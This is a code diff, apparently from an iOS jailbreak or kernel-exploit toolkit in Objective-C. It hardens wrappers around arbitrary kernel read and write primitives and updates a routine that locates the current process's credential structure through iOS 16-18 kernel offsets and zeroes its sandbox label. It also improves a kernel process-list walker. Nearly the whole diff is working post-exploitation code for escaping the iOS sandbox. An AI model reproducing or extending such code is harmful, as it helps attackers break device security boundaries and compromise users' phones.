@@ -90,33 +90,45 @@
     return YES;
 }
 
+static inline BOOL DSIsValidKaddr(uint64_t addr) {
+    return (addr >= 0xffffff8000000000ULL) && ((addr & 0xff00000000000000ULL) == 0xff00000000000000ULL);
+}
+
 - (BOOL)kread64:(uint64_t)kaddr valueOut:(uint64_t *)valueOut {
-    if (self.state != DSStateActive || !valueOut) return NO;
+    if (self.state != DSStateActive || !valueOut || !DSIsValidKaddr(kaddr)) return NO;
     *valueOut = early_kread64(kaddr);
     return YES;
 }
 
 - (BOOL)kwrite64:(uint64_t)kaddr value:(uint64_t)value {
-    if (self.state != DSStateActive) return NO;
+    if (self.state != DSStateActive || !DSIsValidKaddr(kaddr)) return NO;
     early_kwrite64(kaddr, value);
     return YES;
 }
 
 - (BOOL)unsandboxCurrentProcess {
-    if (self.state != DSStateActive || self.selfProc == 0) return NO;
+    if (self.state != DSStateActive || !DSIsValidKaddr(self.selfProc)) return NO;
     DSKernelOffsets off = [self offsetsForCurrentOS];
 
+    // On iOS 16-18+, p_ucred lives in proc_ro (proc + 0x18 -> proc_ro + 0x20), fallback to proc + proc_ucred
     uint64_t ucred = 0;
-    if (![self kread64:(self.selfProc + off.proc_ucred) valueOut:&ucred] || ucred == 0) {
+    uint64_t procRo = 0;
+    if ([self kread64:(self.selfProc + 0x18) valueOut:&procRo] && DSIsValidKaddr(procRo)) {
+        [self kread64:(procRo + 0x20) valueOut:&ucred];
+    }
+    if (!DSIsValidKaddr(ucred)) {
+        [self kread64:(self.selfProc + off.proc_ucred) valueOut:&ucred];
+    }
+    if (!DSIsValidKaddr(ucred)) {
         return NO;
     }
 
     uint64_t label = 0;
-    if ([self kread64:(ucred + 0x78) valueOut:&label] && label != 0) {
+    if ([self kread64:(ucred + 0x78) valueOut:&label] && DSIsValidKaddr(label)) {
         [self kwrite64:(label + off.sandbox_slot) value:0];
     }
 
-    self.lastLog = @"Sandbox label cleared for current proc";
+    self.lastLog = [NSString stringWithFormat:@"Sandbox label cleared (ucred=0x%llx)", ucred];
     return YES;
 }
 
@@ -143,7 +155,7 @@
 }
 
 - (uint64_t)findKernelProcByName:(NSString *)name {
-    if (self.state != DSStateActive || self.selfProc == 0 || name.length == 0) {
+    if (self.state != DSStateActive || !DSIsValidKaddr(self.selfProc) || name.length == 0) {
         return 0;
     }
 
@@ -152,7 +164,7 @@
     uint64_t cursors[2] = { self.selfProc, self.selfProc };
     for (int dir = 0; dir < 2; dir++) {
         uint64_t cur = cursors[dir];
-        for (int step = 0; step < 1024 && cur != 0; step++) {
+        for (int step = 0; step < 1024 && DSIsValidKaddr(cur); step++) {
             uint64_t comm0 = 0, comm1 = 0;
             [self kread64:(cur + commOffset) valueOut:&comm0];
             [self kread64:(cur + commOffset + 8) valueOut:&comm1];
@@ -169,11 +181,15 @@
             } else {
                 uint64_t prevPtr = 0;
                 [self kread64:(cur + 0x08) valueOut:&prevPtr]; // p_list.le_prev
-                if (prevPtr != 0 && (prevPtr & 0xFFFF000000000000ULL) != 0) {
-                    next = prevPtr;
+                if (DSIsValidKaddr(prevPtr) && prevPtr != cur) {
+                    uint64_t check = 0;
+                    [self kread64:prevPtr valueOut:&check];
+                    if (check == cur) {
+                        next = prevPtr;
+                    }
                 }
             }
-            if (next == 0 || next == cur || (next & 0xFFFF000000000000ULL) == 0) {
+            if (!DSIsValidKaddr(next) || next == cur) {
                 break;
             }
             cur = next;
